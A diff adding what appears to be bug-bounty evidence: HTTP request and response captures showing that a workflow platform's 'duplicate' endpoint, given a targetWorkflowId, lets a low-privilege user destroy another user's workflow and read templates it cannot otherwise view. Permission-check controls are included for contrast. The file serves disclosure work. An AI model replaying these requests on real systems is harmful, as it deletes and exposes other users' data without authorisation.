@@ -1,0 +1,208 @@
+### STEP 1 - OWNER (user 267597) creates draft T=f270638b via duplicate, createdBy 267597, published:false / status:draft (BEFORE)
+HTTP/2 201 
+date: Wed, 16 Dec 2026 10:26:50 GMT
+content-type: application/json
+content-length: 4542
+cf-ray: a6acfded59e3d27a-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+access-control-allow-credentials: true
+access-control-expose-headers: Content-Disposition
+
+{"acceptedFileTypes":[".pdf",".docx"],"builderId":267597,"clientId":"7898c8f6-1608-43c9-8b70-0e25a1b542f3","conditions":{},"contractTypeId":null,"contractTypeName":null,"createdBy":267597,"createdDate":"2026-12-16T10:26:48.793106Z","defaultPlaybookId":null,"description":"bb97 researcher-only template SOURCE (clearlovefanboi) BB97-TPL-9A1400. Do not use.","fieldLinks":{},"fieldMappings":[],"fields":{},"form":{"acceptedFileTypes":[],"description":"","id":"1e723753-6476-484f-88f3-ebcade82fc7d","implicitFields":{},"sections":[],"wellKnownFields":{}},"id":"f270638b-ec5e-4c66-917d-e2e72311c8de","implicitFields":[{"description":"date the ticket was created (submitted)","name":"Ticket Created Date","place_holder":null,"type":"DATE"},{"description":"date the final signature is collected (either DocuSign is completed or all signatures completed offline and uploaded)","name":"Date Signed","place_holder":null,"type":"DATE"},{"description":"date the workflow is completed (finalize step completes)","name":"Date Completed","place_holder":null,"type":"DATE"},{"description":"the name of the workflow","name":"Workflow Name","place_holder":null,"type":"SHORT_RESPONSE"},{"description":"the name of the submitter","name":"Submitter Name","place_holder":null,"type":"SHORT_RESPONSE"},{"description":"the department or departments (can be multiple) that the user belongs to - should extend to parent departments if they\u2019re in a sub-department","name":"Submitter Department","place_holder":null,"type":"DEPARTMENT"},{"customSettings":{"options":[{"label":"Company Template","value":"company"},{"label":"Counterparty Paper","value":"counter"}]},"description":"Counterparty Paper OR Company Template - based on what is submitted in the intake form (if they submit a counterparty paper or choose to generate their own document)","name":"Paper Type","place_holder":null,"type":"SINGLE_SELECT"}],"integrationType":"none","isDraft":true,"lastModifiedById":267597,"modifiedDate":"2026-12-16T10:26:48.793106Z","name":"Copy of bb97-dup-tplsrc-9A1400","parentId":null,"parties":{"bb9c5d46-1500-4793-9701-daa53eb84bd4":{"id":"bb9c5d46-1500-4793-9701-daa53eb84bd4","name":"Internal Party 1","type":"company"},"ce07ed2d-c9a8-48fd-85ba-c86ac6c426fb":{"id":"ce07ed2d-c9a8-48fd-85ba-c86ac6c426fb","name":"Counterparty 1","type":"counter"}},"permanentLinkId":null,"prefilledFormData":"","published":false,"settings":{"archiveLocation":{"fileName":[],"filePath":[],"pilotFolderId":null},"dataFieldsMapping":{},"isTurnTrackingEnabled":true,"keepSystemDefaultTicketName":true,"notifications":[],"permissions":{"creator":{"EDIT":[],"FINALIZE":[],"REVIEW":[],"SIGN":[],"TICKET":[]},"fullAccess":{"rule":"INCLUDE","userDepartments":[]},"isCreatorFullAccess":true},"ticketNamingConvention":[]},"signers":{"251041b1-5858-485a-92df-fd0a27892a26":{"default":null,"id":"251041b1-5858-485a-92df-fd0a27892a26","name":"Signer 1","partyId":"bb9c5d46-1500-4793-9701-daa53eb84bd4"},"762931ad-8b2b-443e-b157-ee75983ec688":{"default":null,"id":"762931ad-8b2b-443e-b157-ee75983ec688","name":"Signer 2","partyId":"ce07ed2d-c9a8-48fd-85ba-c86ac6c426fb"}},"stages":{"edit":{"coordinatorId":null,"coordinators":[],"id":"06a96fd6-261f-4879-9ae2-74e8956048ab","isEnabled":true,"label":null,"name":"edit","phases":[],"workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"},"finalize":{"coordinatorId":null,"coordinators":[],"id":"60b70976-7bb7-4c40-a274-61d28a6b08f8","isEnabled":true,"label":null,"name":"finalize","phases":[],"workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"},"review":{"coordinatorId":null,"coordinators":[],"id":"46528000-9e3c-4c6b-943f-199b4b0ffd05","isEnabled":true,"label":null,"name":"review","phases":[],"workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"},"sign":{"coordinatorId":null,"coordinators":[],"id":"24478670-7fcc-488e-a031-5ba780c27f2e","isEnabled":true,"label":null,"name":"sign","phases":[{"approvals":[],"description":"All envelope recipients","id":"7d855cfc-e30e-451f-aada-41ffd5a94e58","position":3,"risks":[],"signers":[],"title":"Recipients"}],"workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"}},"status":"draft","templateDocument":{"cloudLocations":{"original":".evisort/everest/112c8bda-447e-4a10-867e-7e4b48dc22d7"},"fileType":".docx","id":"e9cae78c-926d-4150-9f1b-ad42c13d2a6f","name":"BB97-TPL-9A1400","workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"},"type":"company","versionNumber":0,"versions":[{"activeTickets":0,"id":"f270638b-ec5e-4c66-917d-e2e72311c8de","number":0,"published":false,"totalTickets":0}],"wssDesignated":false}
+
+
+### STEP 2 - OWNER GET /workflows/{T} -> 200 (target exists, 4542 bytes)
+HTTP/2 200 
+date: Wed, 16 Dec 2026 10:26:58 GMT
+content-type: application/json
+content-length: 4542
+cf-ray: a6acfe24eb78d236-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+access-control-allow-credentials: true
+access-control-expose-headers: Content-Disposition
+
+{"acceptedFileTypes":[".pdf",".docx"],"builderId":267597,"clientId":"7898c8f6-1608-43c9-8b70-0e25a1b542f3","conditions":{},"contractTypeId":null,"contractTypeName":null,"createdBy":267597,"createdDate":"2026-12-16T10:26:48.793106Z","defaultPlaybookId":null,"description":"bb97 researcher-only template SOURCE (clearlovefanboi) BB97-TPL-9A1400. Do not use.","fieldLinks":{},"fieldMappings":[],"fields":{},"form":{"acceptedFileTypes":[],"description":"","id":"1e723753-6476-484f-88f3-ebcade82fc7d","implicitFields":{},"sections":[],"wellKnownFields":{}},"id":"f270638b-ec5e-4c66-917d-e2e72311c8de","implicitFields":[{"description":"date the ticket was created (submitted)","name":"Ticket Created Date","place_holder":null,"type":"DATE"},{"description":"date the final signature is collected (either DocuSign is completed or all signatures completed offline and uploaded)","name":"Date Signed","place_holder":null,"type":"DATE"},{"description":"date the workflow is completed (finalize step completes)","name":"Date Completed","place_holder":null,"type":"DATE"},{"description":"the name of the workflow","name":"Workflow Name","place_holder":null,"type":"SHORT_RESPONSE"},{"description":"the name of the submitter","name":"Submitter Name","place_holder":null,"type":"SHORT_RESPONSE"},{"description":"the department or departments (can be multiple) that the user belongs to - should extend to parent departments if they\u2019re in a sub-department","name":"Submitter Department","place_holder":null,"type":"DEPARTMENT"},{"customSettings":{"options":[{"label":"Company Template","value":"company"},{"label":"Counterparty Paper","value":"counter"}]},"description":"Counterparty Paper OR Company Template - based on what is submitted in the intake form (if they submit a counterparty paper or choose to generate their own document)","name":"Paper Type","place_holder":null,"type":"SINGLE_SELECT"}],"integrationType":"none","isDraft":true,"lastModifiedById":267597,"modifiedDate":"2026-12-16T10:26:48.793106Z","name":"Copy of bb97-dup-tplsrc-9A1400","parentId":null,"parties":{"bb9c5d46-1500-4793-9701-daa53eb84bd4":{"id":"bb9c5d46-1500-4793-9701-daa53eb84bd4","name":"Internal Party 1","type":"company"},"ce07ed2d-c9a8-48fd-85ba-c86ac6c426fb":{"id":"ce07ed2d-c9a8-48fd-85ba-c86ac6c426fb","name":"Counterparty 1","type":"counter"}},"permanentLinkId":null,"prefilledFormData":"","published":false,"settings":{"archiveLocation":{"fileName":[],"filePath":[],"pilotFolderId":null},"dataFieldsMapping":{},"isTurnTrackingEnabled":true,"keepSystemDefaultTicketName":true,"notifications":[],"permissions":{"creator":{"EDIT":[],"FINALIZE":[],"REVIEW":[],"SIGN":[],"TICKET":[]},"fullAccess":{"rule":"INCLUDE","userDepartments":[]},"isCreatorFullAccess":true},"ticketNamingConvention":[]},"signers":{"251041b1-5858-485a-92df-fd0a27892a26":{"default":null,"id":"251041b1-5858-485a-92df-fd0a27892a26","name":"Signer 1","partyId":"bb9c5d46-1500-4793-9701-daa53eb84bd4"},"762931ad-8b2b-443e-b157-ee75983ec688":{"default":null,"id":"762931ad-8b2b-443e-b157-ee75983ec688","name":"Signer 2","partyId":"ce07ed2d-c9a8-48fd-85ba-c86ac6c426fb"}},"stages":{"edit":{"coordinatorId":null,"coordinators":[],"id":"06a96fd6-261f-4879-9ae2-74e8956048ab","isEnabled":true,"label":null,"name":"edit","phases":[],"workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"},"finalize":{"coordinatorId":null,"coordinators":[],"id":"60b70976-7bb7-4c40-a274-61d28a6b08f8","isEnabled":true,"label":null,"name":"finalize","phases":[],"workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"},"review":{"coordinatorId":null,"coordinators":[],"id":"46528000-9e3c-4c6b-943f-199b4b0ffd05","isEnabled":true,"label":null,"name":"review","phases":[],"workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"},"sign":{"coordinatorId":null,"coordinators":[],"id":"24478670-7fcc-488e-a031-5ba780c27f2e","isEnabled":true,"label":null,"name":"sign","phases":[{"approvals":[],"description":"All envelope recipients","id":"374422a7-17fa-46f7-a265-3d8e64dfa485","position":3,"risks":[],"signers":[],"title":"Recipients"}],"workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"}},"status":"draft","templateDocument":{"cloudLocations":{"original":".evisort/everest/112c8bda-447e-4a10-867e-7e4b48dc22d7"},"fileType":".docx","id":"e9cae78c-926d-4150-9f1b-ad42c13d2a6f","name":"BB97-TPL-9A1400","workflowId":"f270638b-ec5e-4c66-917d-e2e72311c8de"},"type":"company","versionNumber":0,"versions":[{"activeTickets":0,"id":"f270638b-ec5e-4c66-917d-e2e72311c8de","number":0,"published":false,"totalTickets":0}],"wssDesignated":false}
+
+
+### CONTROL A - LOWPRIV (user 284102) POST /api/v3/permission/bulk/ -> workflow_templates view/create/edit/delete ALL FALSE
+HTTP/2 200 
+date: Wed, 16 Dec 2026 10:28:51 GMT
+content-type: application/json
+content-length: 142
+cf-ray: a6ad00e9ea521db8-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+allow: POST, OPTIONS
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+strict-transport-security: max-age=3600; includeSubDomains; preload
+vary: Cookie, origin
+access-control-allow-credentials: true
+access-control-expose-headers: X-File-Count, X-Not-Permitted-Count, Content-Disposition
+cross-origin-opener-policy: same-origin
+referrer-policy: no-referrer-when-downgrade
+x-content-type-options: nosniff
+x-frame-options: DENY
+
+{"data":{"type":"permission_check","attributes":{"results":{"workflow_templates":{"view":false,"create":false,"edit":false,"delete":false}}}}}
+
+
+### CONTROL B - LOWPRIV GET /workflows/{T} -> 403 'User 284102 does not have permission to any of workflow_templates view'
+HTTP/2 403 
+date: Wed, 16 Dec 2026 10:27:14 GMT
+content-type: text/html; charset=utf-8
+content-length: 70
+cf-ray: a6acfe90a8c73024-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+access-control-allow-credentials: true
+access-control-expose-headers: Content-Disposition
+
+User 284102 does not have permission to any of workflow_templates view
+
+
+### STEP 3 - LOWPRIV POST /workflows/{S}/duplicate?targetWorkflowId={T} -> 201, new copy ba5f3040 createdBy 284102
+HTTP/2 201 
+date: Wed, 16 Dec 2026 10:27:17 GMT
+content-type: application/json
+content-length: 4542
+cf-ray: a6acfe999a5bbbe6-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+access-control-allow-credentials: true
+access-control-expose-headers: Content-Disposition
+
+{"acceptedFileTypes":[".pdf",".docx"],"builderId":284102,"clientId":"7898c8f6-1608-43c9-8b70-0e25a1b542f3","conditions":{},"contractTypeId":null,"contractTypeName":null,"createdBy":284102,"createdDate":"2026-12-16T10:27:16.315167Z","defaultPlaybookId":null,"description":"bb97 researcher-only template SOURCE (clearlovefanboi) BB97-TPL-9A1400. Do not use.","fieldLinks":{},"fieldMappings":[],"fields":{},"form":{"acceptedFileTypes":[],"description":"","id":"ad0fd854-5932-4a5a-a842-23923efb425a","implicitFields":{},"sections":[],"wellKnownFields":{}},"id":"ba5f3040-74d1-4c80-8053-45169240bd54","implicitFields":[{"description":"date the ticket was created (submitted)","name":"Ticket Created Date","place_holder":null,"type":"DATE"},{"description":"date the final signature is collected (either DocuSign is completed or all signatures completed offline and uploaded)","name":"Date Signed","place_holder":null,"type":"DATE"},{"description":"date the workflow is completed (finalize step completes)","name":"Date Completed","place_holder":null,"type":"DATE"},{"description":"the name of the workflow","name":"Workflow Name","place_holder":null,"type":"SHORT_RESPONSE"},{"description":"the name of the submitter","name":"Submitter Name","place_holder":null,"type":"SHORT_RESPONSE"},{"description":"the department or departments (can be multiple) that the user belongs to - should extend to parent departments if they\u2019re in a sub-department","name":"Submitter Department","place_holder":null,"type":"DEPARTMENT"},{"customSettings":{"options":[{"label":"Company Template","value":"company"},{"label":"Counterparty Paper","value":"counter"}]},"description":"Counterparty Paper OR Company Template - based on what is submitted in the intake form (if they submit a counterparty paper or choose to generate their own document)","name":"Paper Type","place_holder":null,"type":"SINGLE_SELECT"}],"integrationType":"none","isDraft":true,"lastModifiedById":284102,"modifiedDate":"2026-12-16T10:27:16.315167Z","name":"Copy of bb97-dup-tplsrc-9A1400","parentId":null,"parties":{"2942d73c-c5d6-4faf-b20c-83bbb91d56a1":{"id":"2942d73c-c5d6-4faf-b20c-83bbb91d56a1","name":"Internal Party 1","type":"company"},"2bed70de-5529-449f-a209-f58c9ac4481e":{"id":"2bed70de-5529-449f-a209-f58c9ac4481e","name":"Counterparty 1","type":"counter"}},"permanentLinkId":null,"prefilledFormData":"","published":false,"settings":{"archiveLocation":{"fileName":[],"filePath":[],"pilotFolderId":null},"dataFieldsMapping":{},"isTurnTrackingEnabled":true,"keepSystemDefaultTicketName":true,"notifications":[],"permissions":{"creator":{"EDIT":[],"FINALIZE":[],"REVIEW":[],"SIGN":[],"TICKET":[]},"fullAccess":{"rule":"INCLUDE","userDepartments":[]},"isCreatorFullAccess":true},"ticketNamingConvention":[]},"signers":{"39505c44-4572-4f7b-8dd4-6fcc35b6a077":{"default":null,"id":"39505c44-4572-4f7b-8dd4-6fcc35b6a077","name":"Signer 2","partyId":"2bed70de-5529-449f-a209-f58c9ac4481e"},"ea75d217-c23b-43da-a822-e4bc57e23dba":{"default":null,"id":"ea75d217-c23b-43da-a822-e4bc57e23dba","name":"Signer 1","partyId":"2942d73c-c5d6-4faf-b20c-83bbb91d56a1"}},"stages":{"edit":{"coordinatorId":null,"coordinators":[],"id":"6bf30cf3-81ee-48e5-a104-5793b65c530f","isEnabled":true,"label":null,"name":"edit","phases":[],"workflowId":"ba5f3040-74d1-4c80-8053-45169240bd54"},"finalize":{"coordinatorId":null,"coordinators":[],"id":"0052e7c9-b575-4b2b-a0bc-ac685908a6c5","isEnabled":true,"label":null,"name":"finalize","phases":[],"workflowId":"ba5f3040-74d1-4c80-8053-45169240bd54"},"review":{"coordinatorId":null,"coordinators":[],"id":"00c578ef-2e70-4fd6-9670-27e02e0fcff1","isEnabled":true,"label":null,"name":"review","phases":[],"workflowId":"ba5f3040-74d1-4c80-8053-45169240bd54"},"sign":{"coordinatorId":null,"coordinators":[],"id":"dd148433-ed7d-43f9-89d4-ccc6fd5bb7c5","isEnabled":true,"label":null,"name":"sign","phases":[{"approvals":[],"description":"All envelope recipients","id":"13b3edcf-0049-4627-b550-9e685f8f5073","position":3,"risks":[],"signers":[],"title":"Recipients"}],"workflowId":"ba5f3040-74d1-4c80-8053-45169240bd54"}},"status":"draft","templateDocument":{"cloudLocations":{"original":".evisort/everest/a1a20427-3e97-4064-812e-343c6d330480"},"fileType":".docx","id":"b2937a6c-a336-4f4f-8e83-01b63389fb1d","name":"BB97-TPL-9A1400","workflowId":"ba5f3040-74d1-4c80-8053-45169240bd54"},"type":"company","versionNumber":0,"versions":[{"activeTickets":0,"id":"ba5f3040-74d1-4c80-8053-45169240bd54","number":0,"published":false,"totalTickets":0}],"wssDesignated":false}
+
+
+### STEP 4 - OWNER GET /workflows/{T} -> 404 'Workflow does not exist. Workflow ID: f270638b-ec5e-4c66-917d-e2e72311c8de' (destroyed)
+HTTP/2 404 
+date: Wed, 16 Dec 2026 10:27:21 GMT
+content-type: application/json
+content-length: 86
+cf-ray: a6acfebc588ed356-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+access-control-allow-credentials: true
+access-control-expose-headers: Content-Disposition
+
+{"data":"Workflow does not exist. Workflow ID: f270638b-ec5e-4c66-917d-e2e72311c8de"}
+
+
+### CONTROL C - LOWPRIV DELETE /workflows/{own workflow S} -> 403 '... workflow_templates delete' (same role, direct delete is gated)
+HTTP/2 403 
+date: Wed, 16 Dec 2026 10:30:53 GMT
+content-type: text/html; charset=utf-8
+content-length: 72
+cf-ray: a6ad03e82e4223d8-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+access-control-allow-credentials: true
+access-control-expose-headers: Content-Disposition
+
+User 284102 does not have permission to any of workflow_templates delete
+
+
+### CONTROL D - no-auth duplicate -> 401 {'error':'Authentication required, missing token'}
+HTTP/2 401 
+date: Wed, 16 Dec 2026 07:48:06 GMT
+content-type: application/json
+content-length: 51
+cf-ray: a6ac1573d9642bbc-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+access-control-allow-credentials: true
+access-control-expose-headers: Content-Disposition
+
+{"error":"Authentication required, missing token"}
+
+
+### CONTROL E - OWNER (user 267597) permission/bulk -> workflow_templates view/create/edit/delete ALL TRUE (the intended audience contrast)
+=== REQUEST (OWNER) 10:28:42 ===
+POST https://pilot.release.evisort.dev/api/v3/permission/bulk/
+Cookie: access_token=[REDACTED]
+
+{"data":{"type":"permission_check","attributes":{"results":{"workflow_templates":{"view":true,"create":true,"edit":true,"delete":true},"documents":{"view":true},"users":{"view":true}}}}}
+=== RESPONSE HEADERS ===
+HTTP/2 200 
+date: Wed, 16 Dec 2026 10:28:43 GMT
+content-type: application/json
+content-length: 186
+cf-ray: a6ad00b4bafe7bc1-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+allow: POST, OPTIONS
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+strict-transport-security: max-age=3600; includeSubDomains; preload
+vary: Cookie, origin
+access-control-allow-credentials: true
+access-control-expose-headers: X-File-Count, X-Not-Permitted-Count, Content-Disposition
+cross-origin-opener-policy: same-origin
+referrer-policy: no-referrer-when-downgrade
+x-content-type-options: nosniff
+x-frame-options: DENY
+set-cookie: __cf_bm=c8Ji86x9uw4enpHIjA6rhq7f_G61sZr5UVtzZ1w2L24-1797416922.3539667-1.0.1.1-EmdfPtRpvgnwjstzwa6oN3UVD9yn2U19odUHKlG0WRFVAxDWmeIf5RoFYtAx.oBBAZJDLvJdtGsz_vZBHIxOGXN05uZUbVyxc4eXoxHMFCukFDWQeEtkc4a0WbZWOmT9; HttpOnly; SameSite=None; Partitioned; Secure; Path=/; Domain=release.evisort.dev; Expires=Wed, 16 Dec 2026 10:58:43 GMT
+
+
+### EXISTENCE ORACLE - OWNER GET /workflows/{T}/parties -> 404 'Workflow does not exist' (10:27:55, minutes after destruction)
+HTTP/2 404 
+date: Wed, 16 Dec 2026 10:27:55 GMT
+content-type: application/json
+content-length: 86
+cf-ray: a6acff8cbfa818ff-FRA
+cf-cache-status: DYNAMIC
+access-control-allow-origin: https://clients.release.evisort.dev
+cache-control: no-cache
+expires: Thu, 01 Jan 1970 00:00:01 GMT
+server: cloudflare
+access-control-allow-credentials: true
+access-control-expose-headers: Content-Disposition
+
+{"data":"Workflow does not exist. Workflow ID: f270638b-ec5e-4c66-917d-e2e72311c8de"}
+
+
+### DISCLOSURE LEG - LOWPRIV POST /workflows/0135ecce-32a9-42a5-804a-e0f143524977/duplicate (source the caller cannot read: GET 403) -> 201, response carries the FULL foreign template definition
+=== REQUEST (LOWPRIV) 10:29:22 ===
+POST https://everest.release.evisort.dev/workflows/0135ecce-32a9-42a5-804a-e0f143524977/duplicate
+Cookie: access_token=[REDACTED]
+
+response body (abridged to key fields; full 8673-byte body in evidence file LOWPRIV-duplicate-foreign-source.txt):
+{
+ "id": "c8c27795-11d3-4396-9fa2-d94452754541",
+ "name": "Copy of bb97-wf-esign",
+ "builderId": 284102,
+ "createdBy": 284102,
+ "clientId": "7898c8f6-1608-43c9-8b70-0e25a1b542f3",
+ "isDraft": true,
+ "published": false,
+ "status": "draft"
+}
+settings.archiveLocation: {"fileName": [{"type": "field", "value": "Workflow Name"}, {"type": "user-content", "value": "_bb97_"}, {"type": "field", "value": "Date Signed"}, {"type": "user-content", "value": "_"}, {"type": "field", "value": "Submitter Name"}], "filePath": [], "pilotFolderId": 1638699}
+signer default (internal principal): [null, {"id": 313192, "role": null, "type": "user"}]
+stages: ["edit", "finalize", "review", "sign"]
